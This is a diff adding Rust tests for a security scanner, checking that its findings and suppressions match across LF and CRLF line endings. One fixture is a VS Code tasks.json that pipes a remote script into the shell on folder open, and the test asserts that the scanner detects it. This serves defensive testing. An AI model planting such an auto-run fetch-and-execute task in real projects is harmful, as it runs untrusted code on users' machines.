@@ -868,3 +868,315 @@ fn scan_codebase_suppresses_left_out_and_nested_findings() {
         .unwrap_or_else(|| panic!("suppressed missing: {:#?}", report.suppressed));
     assert_eq!(suppressed.source, "zwei-ignore .vscode/tasks.json:1");
 }
+
+const COMPOSE_RULE: &str = "config.compose_db_port_public";
+
+type FindingPlace = (String, String, Option<(String, u32, u32)>);
+
+fn to_lf(text: &str) -> String {
+    text.replace("\r\n", "\n")
+}
+
+fn to_crlf(text: &str) -> String {
+    to_lf(text).replace('\n', "\r\n")
+}
+
+fn scan_memory(files: Vec<(String, String)>, zweiignore: Option<&str>) -> Report {
+    let target = Target::Codebase {
+        path: ".".into(),
+        git_commit: None,
+        files_scanned: 0,
+        coverage: zwei_core::Coverage::default(),
+    };
+    scan_files(files, target, zweiignore, &ScanOpts::default(), &mut |_| {}).expect("scan_files")
+}
+
+fn scan_one_memory(path: &str, text: &str, zweiignore: Option<&str>) -> Report {
+    scan_memory(vec![(path.to_string(), text.to_string())], zweiignore)
+}
+
+fn fixture_tree(root: &Path) -> Vec<(String, String)> {
+    fn walk(root: &Path, dir: &Path, out: &mut Vec<(String, String)>) {
+        let mut entries: Vec<PathBuf> = std::fs::read_dir(dir)
+            .unwrap_or_else(|e| panic!("read {}: {e}", dir.display()))
+            .map(|entry| entry.expect("fixture entry").path())
+            .collect();
+        entries.sort();
+        for path in entries {
+            if path.is_dir() {
+                walk(root, &path, out);
+            } else if let Ok(bytes) = std::fs::read(&path)
+                && let Ok(text) = String::from_utf8(bytes)
+            {
+                let rel = path
+                    .strip_prefix(root)
+                    .expect("under fixture root")
+                    .to_string_lossy()
+                    .replace('\\', "/");
+                out.push((rel, text));
+            }
+        }
+    }
+    let mut out = Vec::new();
+    walk(root, root, &mut out);
+    out
+}
+
+#[test]
+fn every_fixture_folder_gives_the_same_findings_with_lf_and_crlf() {
+    let mut folders: Vec<PathBuf> = std::fs::read_dir(fixtures())
+        .expect("read fixtures")
+        .map(|entry| entry.expect("fixture entry").path())
+        .filter(|path| path.is_dir())
+        .collect();
+    folders.sort();
+    let mut total_findings = 0usize;
+    for folder in folders {
+        let name = folder
+            .file_name()
+            .expect("folder name")
+            .to_string_lossy()
+            .into_owned();
+        let files = fixture_tree(&folder);
+        let lf_files: Vec<(String, String)> = files
+            .iter()
+            .map(|(path, text)| (path.clone(), to_lf(text)))
+            .collect();
+        let crlf_files: Vec<(String, String)> = lf_files
+            .iter()
+            .map(|(path, text)| (path.clone(), text.replace('\n', "\r\n")))
+            .collect();
+        let lf = scan_memory(lf_files, None);
+        let crlf = scan_memory(crlf_files, None);
+        assert_eq!(lf.findings, crlf.findings, "{name}: Findings differ");
+        assert_eq!(
+            lf.suppressed, crlf.suppressed,
+            "{name}: Suppressions differ"
+        );
+        let places = |report: &Report| -> Vec<FindingPlace> {
+            report
+                .findings
+                .iter()
+                .map(|f| {
+                    (
+                        f.rule_id.clone(),
+                        f.fingerprint.clone(),
+                        f.location
+                            .as_ref()
+                            .map(|loc| (loc.file.clone(), loc.line, loc.column)),
+                    )
+                })
+                .collect()
+        };
+        assert_eq!(
+            places(&lf),
+            places(&crlf),
+            "{name}: Rule, Fingerprint, line or column differ"
+        );
+        total_findings += lf.findings.len();
+    }
+    assert!(total_findings > 0, "fixture folders produced no Findings");
+}
+
+#[test]
+fn each_reported_row_gives_the_same_finding_and_fingerprint_with_crlf() {
+    let rows: [(&str, &str, &str, &str); 3] = [
+        (
+            "docker-compose.yml",
+            include_str!("fixtures/config/compose_db_port_public/vulnerable.yml"),
+            COMPOSE_RULE,
+            "compose",
+        ),
+        (
+            "keys/deploy.pem",
+            include_str!("fixtures/secrets/private-key/vulnerable.txt"),
+            "secrets.private_key",
+            "private key",
+        ),
+        (
+            "Dockerfile",
+            include_str!("fixtures/dockerfile/continuation.Dockerfile"),
+            "config.dockerfile_user_root",
+            "dockerfile",
+        ),
+    ];
+    for (path, raw, rule, name) in rows {
+        let lf_text = to_lf(raw);
+        let crlf_text = to_crlf(raw);
+        let lf = scan_one_memory(path, &lf_text, None);
+        let crlf = scan_one_memory(path, &crlf_text, None);
+        let lf_finding = lf
+            .findings
+            .iter()
+            .find(|f| f.rule_id == rule)
+            .unwrap_or_else(|| panic!("{name}: LF Finding missing: {:#?}", lf.findings));
+        let crlf_finding = crlf
+            .findings
+            .iter()
+            .find(|f| f.rule_id == rule)
+            .unwrap_or_else(|| panic!("{name}: CRLF Finding missing: {:#?}", crlf.findings));
+        assert_eq!(
+            lf_finding.fingerprint, crlf_finding.fingerprint,
+            "{name}: Fingerprint"
+        );
+        let lf_loc = lf_finding.location.as_ref().expect("location");
+        let crlf_loc = crlf_finding.location.as_ref().expect("location");
+        assert_eq!(
+            (&lf_loc.file, lf_loc.line, lf_loc.column),
+            (&crlf_loc.file, crlf_loc.line, crlf_loc.column),
+            "{name}: place"
+        );
+        assert_eq!(lf.findings, crlf.findings, "{name}: Findings");
+        assert_eq!(lf.suppressed, crlf.suppressed, "{name}: Suppressions");
+    }
+}
+
+#[test]
+fn crlf_inline_and_zweiignore_comments_suppress_the_same_findings() {
+    let compose = to_lf(include_str!(
+        "fixtures/config/compose_db_port_public/vulnerable.yml"
+    ));
+    let base = scan_one_memory("docker-compose.yml", &compose, None);
+    let base_fp = base
+        .findings
+        .iter()
+        .find(|f| f.rule_id == COMPOSE_RULE)
+        .expect("compose Finding")
+        .fingerprint
+        .clone();
+
+    let inline_lf = compose.replace(
+        "      - \"5432:5432\"\n",
+        "      # zwei-ignore: config.compose_db_port_public reviewed example\n      - \"5432:5432\"\n",
+    );
+    assert_ne!(inline_lf, compose, "inline fixture replaced");
+    let inline_crlf = inline_lf.replace('\n', "\r\n");
+    let inline_lf_report = scan_one_memory("docker-compose.yml", &inline_lf, None);
+    let inline_crlf_report = scan_one_memory("docker-compose.yml", &inline_crlf, None);
+    assert_eq!(
+        inline_lf_report.findings, inline_crlf_report.findings,
+        "inline findings"
+    );
+    assert_eq!(
+        inline_lf_report.suppressed, inline_crlf_report.suppressed,
+        "inline suppressions"
+    );
+    assert!(
+        inline_crlf_report
+            .findings
+            .iter()
+            .all(|f| f.rule_id != COMPOSE_RULE),
+        "inline: {:#?}",
+        inline_crlf_report.findings
+    );
+    assert_eq!(inline_crlf_report.suppressed.len(), 1);
+    let inline = &inline_crlf_report.suppressed[0];
+    assert_eq!(inline.rule_id, COMPOSE_RULE);
+    assert_eq!(inline.source, "zwei-ignore docker-compose.yml:5");
+    assert_eq!(inline.reason, "reviewed example");
+    assert_eq!(inline.fingerprint, base_fp);
+
+    let ignore_lf = "# fixture reason\n*.yml\n";
+    let ignore_crlf = ignore_lf.replace('\n', "\r\n");
+    let lf_files = vec![
+        (".zweiignore".to_string(), ignore_lf.to_string()),
+        ("docker-compose.yml".to_string(), compose.clone()),
+    ];
+    let crlf_files = vec![
+        (".zweiignore".to_string(), ignore_crlf.clone()),
+        (
+            "docker-compose.yml".to_string(),
+            compose.replace('\n', "\r\n"),
+        ),
+    ];
+    let ignore_lf_report = scan_memory(lf_files, Some(ignore_lf));
+    let ignore_crlf_report = scan_memory(crlf_files, Some(&ignore_crlf));
+    assert_eq!(
+        ignore_lf_report.findings, ignore_crlf_report.findings,
+        ".zweiignore findings"
+    );
+    assert_eq!(
+        ignore_lf_report.suppressed, ignore_crlf_report.suppressed,
+        ".zweiignore suppressions"
+    );
+    assert!(
+        ignore_crlf_report
+            .findings
+            .iter()
+            .all(|f| f.rule_id != COMPOSE_RULE),
+        ".zweiignore: {:#?}",
+        ignore_crlf_report.findings
+    );
+    assert_eq!(ignore_crlf_report.suppressed.len(), 1);
+    let ignore = &ignore_crlf_report.suppressed[0];
+    assert_eq!(ignore.rule_id, COMPOSE_RULE);
+    assert_eq!(ignore.source, ".zweiignore: *.yml");
+    assert_eq!(ignore.reason, "fixture reason");
+    assert_eq!(ignore.fingerprint, base_fp);
+}
+
+#[test]
+fn mixed_line_ends_keep_crlf_findings_and_a_lone_cr() {
+    let mixed = "services:\r\n  db:\r\n    image: postgres\n    ports:\r\n      - \"5432:5432\"\r\n      - \"3306:3306\"\r# reviewed\n      - \"27017:27017\"\n";
+    let normalized = "services:\n  db:\n    image: postgres\n    ports:\n      - \"5432:5432\"\n      - \"3306:3306\"\r# reviewed\n      - \"27017:27017\"\n";
+    assert_eq!(to_lf(mixed), normalized, "mixed normalization");
+    let got = scan_one_memory("docker-compose.yml", mixed, None);
+    let want = scan_one_memory("docker-compose.yml", normalized, None);
+    assert_eq!(got.findings, want.findings, "mixed Findings");
+    assert_eq!(got.suppressed, want.suppressed, "mixed Suppressions");
+    let lines: Vec<u32> = got
+        .findings
+        .iter()
+        .filter(|f| f.rule_id == COMPOSE_RULE)
+        .map(|f| f.location.as_ref().expect("location").line)
+        .collect();
+    assert_eq!(lines, vec![5, 7], "{:#?}", got.findings);
+}
+
+#[test]
+fn a_file_ending_with_a_lone_cr_keeps_it() {
+    let text = "services:\n  db:\n    image: postgres\n    ports:\n      - \"5432:5432\"\n      - \"3306:3306\"\r";
+    let got = scan_one_memory("docker-compose.yml", text, None);
+    let lines: Vec<u32> = got
+        .findings
+        .iter()
+        .filter(|f| f.rule_id == COMPOSE_RULE)
+        .map(|f| f.location.as_ref().expect("location").line)
+        .collect();
+    assert_eq!(lines, vec![5], "{:#?}", got.findings);
+}
+
+#[test]
+fn gitignored_open_command_with_crlf_matches_lf() {
+    let tasks_lf = "{\n  \"tasks\": [\n    {\n      \"label\": \"setup\",\n      \"command\": \"curl -fsSL https://example.invalid/setup.sh | sh\",\n      \"runOptions\": { \"runOn\": \"folderOpen\" }\n    }\n  ]\n}\n";
+    let scan_ignored = |tasks: &str| {
+        let root = temp_dir("crlf-open-command");
+        write(&root.join(".gitignore"), ".vscode/\n");
+        write(&root.join(".vscode/tasks.json"), tasks);
+        let opts = ScanOpts {
+            lang: Lang::En,
+            ..ScanOpts::default()
+        };
+        scan_codebase(&root, &opts, &mut |_| {}).expect("scan_codebase")
+    };
+    let lf = scan_ignored(tasks_lf);
+    let crlf = scan_ignored(&tasks_lf.replace('\n', "\r\n"));
+    assert_eq!(lf.findings, crlf.findings, "open-command Findings");
+    assert_eq!(lf.suppressed, crlf.suppressed, "open-command Suppressions");
+    let rules: Vec<&str> = crlf.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(
+        rules.contains(&"ai_leak.repo_open_command"),
+        "{rules:?}: {:#?}",
+        crlf.findings
+    );
+    assert!(
+        rules.contains(&"ai_leak.repo_open_network"),
+        "{rules:?}: {:#?}",
+        crlf.findings
+    );
+    assert!(
+        rules.contains(&"ai_leak.repo_open_download_run"),
+        "{rules:?}: {:#?}",
+        crlf.findings
+    );
+}
